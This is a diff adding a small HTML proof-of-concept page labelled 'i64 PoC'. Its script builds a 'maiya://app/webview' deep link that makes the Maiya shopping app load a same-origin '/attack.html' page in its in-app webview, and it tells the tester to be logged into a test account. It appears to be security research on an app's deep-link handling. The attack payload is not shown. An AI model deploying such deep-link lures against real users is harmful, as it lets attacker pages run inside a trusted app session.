@@ -1,0 +1,19 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>i64 PoC</title>
+</head>
+<body>
+<h3>i64 PoC</h3>
+<p><a id="open" href="#">打开买吖 · 进入验证页</a></p>
+<p>若未自动跳转，请确认已安装买吖 App 且已登录测试账号。</p>
+
+<script>
+const target = location.origin + "/attack.html";
+document.getElementById("open").href =
+  "maiya://app/webview?url=" + encodeURIComponent(target);
+</script>
+</body>
+</html>
